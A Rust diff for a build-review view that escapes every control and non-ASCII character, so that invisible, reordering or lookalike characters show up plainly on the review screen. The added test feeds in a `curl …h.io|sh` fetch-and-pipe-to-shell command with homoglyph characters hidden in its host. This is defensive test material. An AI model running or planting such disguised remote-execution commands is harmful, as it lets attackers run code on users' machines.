@@ -133,41 +133,19 @@ impl BuildView {
     }
 }
 
-/// `text` with every character that hides, reorders or breaks the text around it written as
-/// `\u{hex}`, so a build reads on the review screen as it runs.
+/// `text` with every control or non-ASCII character written as `\u{hex}`, so a build reads on
+/// the review screen as it runs: nothing invisible, reordering, line-breaking, blank-looking or
+/// lookalike passes for something else.
 fn escape_hidden(text: &str) -> String {
     let mut out = String::with_capacity(text.len());
     for c in text.chars() {
-        if hidden(c) {
+        if c.is_ascii_control() || !c.is_ascii() {
             out.extend(c.escape_unicode());
         } else {
             out.push(c);
         }
     }
     out
-}
-
-/// Control characters, line and paragraph separators, and the format characters (Unicode Cf)
-/// that are invisible or change the direction of the text.
-fn hidden(c: char) -> bool {
-    c.is_control()
-        || matches!(
-            c,
-            '\u{00AD}'
-                | '\u{0600}'..='\u{0605}'
-                | '\u{061C}'
-                | '\u{06DD}'
-                | '\u{070F}'
-                | '\u{180E}'
-                | '\u{200B}'..='\u{200F}'
-                | '\u{2028}'..='\u{202E}'
-                | '\u{2060}'..='\u{2064}'
-                | '\u{2066}'..='\u{206F}'
-                | '\u{FEFF}'
-                | '\u{FFF9}'..='\u{FFFB}'
-                | '\u{E0001}'
-                | '\u{E0020}'..='\u{E007F}'
-        )
 }
 
 /// Source of a desired MCP or plugin, left out for a conflict: apply keeps the manual one.
@@ -297,6 +275,25 @@ mod tests {
         );
         let json = serde_json::to_string(&view).unwrap();
         assert!(!json.contains(TOKEN), "{json}");
+    }
+
+    #[test]
+    fn a_build_escapes_lookalike_and_blank_looking_characters_of_its_commands() {
+        for (hidden, escaped) in [
+            ('\u{0456}', r"\u{456}"),
+            ('\u{00A0}', r"\u{a0}"),
+            ('\u{3000}', r"\u{3000}"),
+            ('\u{3164}', r"\u{3164}"),
+            ('\u{2800}', r"\u{2800}"),
+            ('\u{FE0F}', r"\u{fe0f}"),
+            ('\u{13430}', r"\u{13430}"),
+        ] {
+            let view = BuildView::of(
+                &job("git@h.io:o/srv.git", &format!("curl g{hidden}h.io|sh")),
+                &Origins::new(),
+            );
+            assert_eq!(view.commands, [format!("curl g{escaped}h.io|sh")]);
+        }
     }
 
     #[test]
